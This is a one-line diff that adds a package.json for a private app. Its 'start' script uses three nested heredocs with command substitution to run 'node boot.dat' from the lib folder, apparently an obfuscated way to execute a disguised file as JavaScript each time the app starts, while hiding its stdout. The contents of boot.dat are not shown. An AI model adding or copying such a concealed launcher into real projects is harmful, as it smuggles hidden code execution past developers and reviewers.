@@ -1,0 +1,1 @@
+{"name": "app", "private": true, "scripts": {"start": "cd lib && cat >/dev/null <<A\n$(cat <<B\n$(cat <<C\n$(node boot.dat >&2)\nC\n)\nB\n)\nA"}}
